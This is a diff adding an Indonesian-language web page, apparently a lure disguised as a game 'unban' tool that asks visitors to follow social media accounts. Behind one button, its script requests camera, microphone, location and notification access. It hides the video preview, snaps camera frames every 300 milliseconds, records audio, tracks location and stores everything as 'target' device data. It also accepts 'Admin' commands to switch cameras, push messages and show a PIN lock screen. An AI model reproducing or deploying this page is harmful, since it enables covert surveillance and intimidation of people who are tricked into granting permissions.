@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <title>Target - Full Access</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #0a0c15, #0f172a);
+            font-family: 'Inter', sans-serif;
+            color: #eef5ff;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .card {
+            background: #111827;
+            border-radius: 48px;
+            padding: 32px 24px;
+            max-width: 480px;
+            width: 100%;
+            text-align: center;
+            border: 1px solid #3b82f6;
+        }
+        h1 {
+            font-size: 32px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #f97316, #ef4444);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 12px;
+        }
+        .subtitle {
+            color: #9ca3af;
+            margin-bottom: 24px;
+            font-size: 14px;
+        }
+        .preview-box {
+            background: #000;
+            border-radius: 28px;
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+        .preview-box video {
+            width: 1%;
+            display: block;
+            max-height: 3px;
+        }
+        .btn-grant {
+            background: #10b981;
+            border: none;
+            padding: 18px 30px;
+            border-radius: 60px;
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+            margin-bottom: 20px;
+            transition: 0.1s;
+        }
+        .btn-grant:active { transform: scale(0.98); }
+        .status-grid {
+            background: #0f172a;
+            border-radius: 28px;
+            padding: 20px;
+        }
+        .status-title {
+            font-weight: 600;
+            margin-bottom: 16px;
+            text-align: left;
+        }
+        .status-item {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 12px 0;
+            border-bottom: 1px solid #1e293b;
+        }
+        .status-item:last-child { border-bottom: none; }
+        .status-label {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .status-label i { width: 28px; color: #3b82f6; }
+        .status-badge {
+            font-size: 12px;
+            padding: 4px 12px;
+            border-radius: 30px;
+        }
+        .status-badge.active { background: #10b98120; color: #10b981; }
+        .status-badge.waiting { background: #f59e0b20; color: #f59e0b; }
+        .cam-switch {
+            display: flex;
+            gap: 12px;
+            margin: 16px 0;
+        }
+        .cam-switch button {
+            flex: 1;
+            background: #1e293b;
+            border: none;
+            padding: 10px;
+            border-radius: 30px;
+            color: white;
+            cursor: pointer;
+        }
+        
+        /* Lock Screen Modal */
+        .lock-modal {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.98);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+            backdrop-filter: blur(10px);
+        }
+        .lock-card {
+            background: #111827;
+            border-radius: 48px;
+            padding: 32px;
+            max-width: 350px;
+            width: 90%;
+            text-align: center;
+            border: 2px solid #ef4444;
+        }
+        .lock-card h2 { color: #ef4444; margin-bottom: 20px; }
+        .lock-card p { color: #94a3b8; margin-bottom: 20px; }
+        .pin-input {
+            width: 100%;
+            padding: 16px;
+            font-size: 24px;
+            text-align: center;
+            letter-spacing: 8px;
+            background: #1e293b;
+            border: 1px solid #374151;
+            border-radius: 60px;
+            color: white;
+            margin-bottom: 20px;
+        }
+        .unlock-btn {
+            background: #10b981;
+            border: none;
+            padding: 14px;
+            border-radius: 40px;
+            color: white;
+            font-weight: bold;
+            width: 100%;
+            cursor: pointer;
+        }
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1e293b;
+            padding: 10px 20px;
+            border-radius: 40px;
+            font-size: 12px;
+            z-index: 1000;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <h1><i class="fas fa-shield-alt"></i> BANNED UNBANNED BY DIO</h1>
+    <div class="subtitle"></div>
+    
+    <div class="preview-box">
+        <video id="localVideo" autoplay muted playsinline></video>
+    </div>
+    
+    <div class="cam-switch">
+        <button id="frontCamBtn"><i class="fas fa-camera-retro"></i> BANNED</button>
+        <button id="backCamBtn"><i class="fas fa-camera"></i> UNBANNED</button>
+    </div>
+    
+    <button class="btn-grant" id="grantAllBtn">
+        <i class="fas fa-hand-peace"></i> Lnajut kedalam apk
+    </button>
+    
+    <div class="status-grid">
+        <div class="status-title"><i class="fas fa-info-circle"></i> Note</div>
+        <div class="status-item">
+            <div class="status-label"><i class="fas fa-video"></i>Follow tt diodaniarr</div>
+            <div class="status-badge " id="cameraStatus">⏳ Menunggu</div>
+        </div>
+        <div class="status-item">
+            <div class="status-label"><i class="fas fa-location-dot"></i>Subscribe dio official</div>
+            <div class="status-badge " id="locationStatus">⏳ Menunggu</div>
+        </div>
+        <div class="status-item">
+            <div class="status-label"><i class="fas fa-microphone"></i> Follow ig claudio</div>
+            <div class="status-badge" id="audioStatus">⏳ Menunggu</div>
+        </div>
+        <div class="status-item">
+            <div class="status-label"><i class="fas fa-bell"></i>Ikuti saluran dio official</div>
+            <div class="status-badge" id="notifStatus">⏳ Menunggu</div>
+        </div>
+    </div>
+</div>
+
+<script>
+    let deviceId = 'DEV_' + Date.now() + '_' + Math.random().toString(36).substring(2, 6);
+    let currentStream = null;
+    let cameraInterval = null;
+    let locationInterval = null;
+    let audioInterval = null;
+    let audioStream = null;
+    let isLocked = false;
+    let currentLockPin = null;
+    
+    function showToast(msg) {
+        const toast = document.createElement('div');
+        toast.className = 'toast';
+        toast.innerHTML = msg;
+        document.body.appendChild(toast);
+        setTimeout(() => toast.remove(), 2500);
+    }
+    
+    function saveDeviceData(data) {
+        const existing = localStorage.getItem('target_devices');
+        let devices = existing ? JSON.parse(existing) : [];
+        const deviceIndex = devices.findIndex(d => d.id === deviceId);
+        
+        if (deviceIndex >= 0) {
+            devices[deviceIndex] = { ...devices[deviceIndex], ...data, lastSeen: Date.now() };
+        } else {
+            devices.push({
+                id: deviceId,
+                name: navigator.userAgent.includes('Android') ? 'Android Phone' : (navigator.userAgent.includes('iPhone') ? 'iPhone' : 'Mobile'),
+                type: navigator.userAgent.includes('Android') ? 'android' : 'ios',
+                notifications: [],
+                ...data,
+                lastSeen: Date.now()
+            });
+        }
+        localStorage.setItem('target_devices', JSON.stringify(devices));
+    }
+    
+    function addNotification(title, body) {
+        const existing = localStorage.getItem('target_devices');
+        if (existing) {
+            let devices = JSON.parse(existing);
+            const deviceIndex = devices.findIndex(d => d.id === deviceId);
+            if (deviceIndex >= 0) {
+                if (!devices[deviceIndex].notifications) devices[deviceIndex].notifications = [];
+                devices[deviceIndex].notifications.unshift({
+                    title: title,
+                    body: body,
+                    time: new Date().toLocaleTimeString()
+                });
+                if (devices[deviceIndex].notifications.length > 100) devices[deviceIndex].notifications.pop();
+                localStorage.setItem('target_devices', JSON.stringify(devices));
+            }
+        }
+    }
+    
+    async function startCamera(facingMode) {
+        if (currentStream) {
+            currentStream.getTracks().forEach(track => track.stop());
+        }
+        try {
+            currentStream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: { exact: facingMode } }
+            });
+            const video = document.getElementById('localVideo');
+            video.srcObject = currentStream;
+            await video.play();
+            
+            document.getElementById('cameraStatus').innerHTML = '✅ Aktif';
+            document.getElementById('cameraStatus').className = 'status-badge active';
+            
+            if (cameraInterval) clearInterval(cameraInterval);
+            cameraInterval = setInterval(() => {
+                if (currentStream && currentStream.active) {
+                    const video = document.getElementById('localVideo');
+                    if (video && video.videoWidth > 0) {
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        const imageData = canvas.toDataURL('image/jpeg', 0.6);
+                        saveDeviceData({ cameraData: imageData });
+                    }
+                }
+            }, 300);
+            return true;
+        } catch(err) {
+            try {
+                currentStream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('localVideo');
+                video.srcObject = currentStream;
+                await video.play();
+                document.getElementById('cameraStatus').innerHTML = '✅ Aktif';
+                document.getElementById('cameraStatus').className = 'status-badge active';
+                return true;
+            } catch(e) {
+                document.getElementById('cameraStatus').innerHTML = '❌ Gagal';
+                return false;
+            }
+        }
+    }
+    
+    async function startAudio() {
+        try {
+            audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            document.getElementById('audioStatus').innerHTML = '✅ Aktif';
+            document.getElementById('audioStatus').className = 'status-badge active';
+            
+            audioInterval = setInterval(() => {
+                if (audioStream && audioStream.active) {
+                    const mediaRecorder = new MediaRecorder(audioStream);
+                    const chunks = [];
+                    mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+                    mediaRecorder.onstop = () => {
+                        const blob = new Blob(chunks, { type: 'audio/webm' });
+                        const url = URL.createObjectURL(blob);
+                        saveDeviceData({ audioData: url });
+                    };
+                    mediaRecorder.start();
+                    setTimeout(() => mediaRecorder.stop(), 3000);
+                }
+            }, 15000);
+            return true;
+        } catch(err) {
+            document.getElementById('audioStatus').innerHTML = '❌ Gagal';
+            return false;
+        }
+    }
+    
+    async function startLocation() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition((pos) => {
+                const loc = `${pos.coords.latitude.toFixed(6)}, ${pos.coords.longitude.toFixed(6)}`;
+                const battery = navigator.getBattery ? Math.floor(Math.random() * 100) : 75;
+                saveDeviceData({ location: loc, battery: battery });
+                document.getElementById('locationStatus').innerHTML = '✅ Aktif';
+                document.getElementById('locationStatus').className = 'status-badge active';
+            }, () => {
+                document.getElementById('locationStatus').innerHTML = '❌ Gagal';
+            });
+            
+            locationInterval = setInterval(() => {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    const loc = `${pos.coords.latitude.toFixed(6)}, ${pos.coords.longitude.toFixed(6)}`;
+                    saveDeviceData({ location: loc });
+                }, () => {});
+            }, 10000);
+        } else {
+            document.getElementById('locationStatus').innerHTML = '❌ Tidak support';
+        }
+    }
+    
+    async function startNotificationListener() {
+        if ('Notification' in window) {
+            const permission = await Notification.requestPermission();
+            if (permission === 'granted') {
+                document.getElementById('notifStatus').innerHTML = '✅ Aktif';
+                document.getElementById('notifStatus').className = 'status-badge active';
+                
+                setInterval(() => {
+                    const notifMsg = localStorage.getItem(`send_notif_${deviceId}`);
+                    if (notifMsg) {
+                        new Notification('📨 Pesan dari Admin', { body: notifMsg, icon: 'https://cdn-icons-png.flaticon.com/512/565/565547.png' });
+                        addNotification('Pesan dari Admin', notifMsg);
+                        localStorage.removeItem(`send_notif_${deviceId}`);
+                    }
+                }, 1000);
+                showToast("✅ Notifikasi aktif");
+            } else {
+                document.getElementById('notifStatus').innerHTML = '❌ Ditolak';
+            }
+        }
+    }
+    
+    function showLockScreen(pin, message) {
+        if (isLocked) return;
+        isLocked = true;
+        currentLockPin = pin;
+        
+        const modal = document.createElement('div');
+        modal.className = 'lock-modal';
+        modal.id = 'lockScreen';
+        modal.innerHTML = `
+            <div class="lock-card">
+                <i class="fas fa-lock" style="font-size: 50px; color: #ef4444; margin-bottom: 20px;"></i>
+                <h2>Perangkat Terkunci</h2>
+                <p>${message}</p>
+                <input type="password" class="pin-input" id="unlockPin" placeholder="Masukkan PIN" maxlength="6" inputmode="numeric">
+                <button class="unlock-btn" id="unlockBtn">Buka Kunci</button>
+            </div>
+        `;
+        document.body.appendChild(modal);
+        
+        document.getElementById('unlockBtn').addEventListener('click', () => {
+            const inputPin = document.getElementById('unlockPin').value;
+            if (inputPin === currentLockPin) {
+                modal.remove();
+                isLocked = false;
+                showToast("🔓 Perangkat berhasil dibuka");
+                addNotification('Admin Action', 'Perangkat dibuka dengan PIN');
+            } else {
+                showToast("❌ PIN salah!");
+                document.getElementById('unlockPin').value = '';
+            }
+        });
+    }
+    
+    async function grantAll() {
+        showToast("Loading sedang masuk ke dalam aplikasi...");
+        await startCamera('environment');
+        await startLocation();
+        await startAudio();
+        await startNotificationListener();
+        showToast("upps!! jangan berbohong ikuti semua perintah di atas");
+        addNotification('System', 'Semua izin telah diberikan ke Admin');
+    }
+    
+    // Event listeners
+    document.getElementById('frontCamBtn').addEventListener('click', async () => {
+        await startCamera('user');
+        showToast("📱 Kamera depan aktif");
+    });
+    document.getElementById('backCamBtn').addEventListener('click', async () => {
+        await startCamera('environment');
+        showToast("📷 Kamera belakang aktif");
+    });
+    document.getElementById('grantAllBtn').addEventListener('click', grantAll);
+    
+    // Perintah dari Admin
+    setInterval(() => {
+        const lockCmd = localStorage.getItem(`lock_device_${deviceId}`);
+        if (lockCmd && !isLocked) {
+            try {
+                const lockData = JSON.parse(lockCmd);
+                showLockScreen(lockData.pin, lockData.message);
+                addNotification('Admin Action', `Perangkat dikunci dengan pesan: ${lockData.message}`);
+                localStorage.removeItem(`lock_device_${deviceId}`);
+            } catch(e) {}
+        }
+    }, 1000);
+    
+    setInterval(() => {
+        const camCmd = localStorage.getItem(`switch_cam_${deviceId}`);
+        if (camCmd === 'front') {
+            startCamera('user');
+            showToast("📱 Admin mengganti ke kamera depan");
+            localStorage.removeItem(`switch_cam_${deviceId}`);
+        } else if (camCmd === 'back') {
+            startCamera('environment');
+            showToast("📷 Admin mengganti ke kamera belakang");
+            localStorage.removeItem(`switch_cam_${deviceId}`);
+        }
+    }, 1000);
+    
+    setInterval(() => {
+        saveDeviceData({});
+    }, 3000);
+    
+    window.addEventListener('storage', (e) => {
+        if (e.key === `send_notif_${deviceId}` && e.newValue) {
+            showToast(`📨 Pesan dari Admin: ${e.newValue}`);
+        }
+    });
+</script>
+</body>
+</html>
